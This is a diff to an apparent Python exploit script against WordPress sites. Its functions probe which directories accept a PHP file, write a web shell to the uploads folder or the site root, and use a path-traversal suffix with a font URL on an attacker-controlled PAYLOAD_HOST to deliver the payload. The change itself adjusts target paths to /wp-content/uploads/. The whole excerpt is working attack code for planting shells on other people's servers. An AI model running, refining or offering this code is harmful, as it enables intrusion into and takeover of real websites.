@@ -120,11 +120,11 @@ def fingerprint(s, base):
 def write_mode(s, base):
     probe = f"zz-{random.randint(100000, 999999)}.php"
     try:
-        up = s.get(f"{base}/wp-content/{probe}", timeout=20).status_code
+        up = s.get(f"{base}/wp-content/uploads/{probe}", timeout=20).status_code
     except requests.RequestException:
         up = 0
     try:
-        root = s.get(f"{base}/{probe}", timeout=20).status_code
+        root = s.get(f"{base}/wp-content/{probe}", timeout=20).status_code
     except requests.RequestException:
         root = 0
     if up in (403, 401) and root == 404:
@@ -224,7 +224,7 @@ def run_chain(s, base, shell_name, shell_bytes, deploy, quiet=False):
         print(f"{Y}[INFO] uploads blocked - writing to docroot{X}")
     shell_url = None
     if shell_name:
-        prefix = f"{base}/" if mode == "docroot" else f"{base}/wp-content/"
+        prefix = f"{base}/" if mode == "docroot" else f"{base}/wp-content/uploads/"
         shell_url = prefix + shell_name
         if deploy and shell_bytes:
             names = []
@@ -260,7 +260,7 @@ def run_chain(s, base, shell_name, shell_bytes, deploy, quiet=False):
         proof_url = f"{base}/{proof_name}"
     else:
         SUFFIX[token] = "../" * 5 + f"uploads/{proof_name}"
-        proof_url = f"{base}/wp-content/{proof_name}"
+        proof_url = f"{base}/wp-content/uploads/{proof_name}"
     fonts = [f"https://{PAYLOAD_HOST}/t{token}//fonts.googleapis.com/css2/roboto.woff2"]
     if deploy and shell_name and shell_bytes:
         dtoken = token + "d"
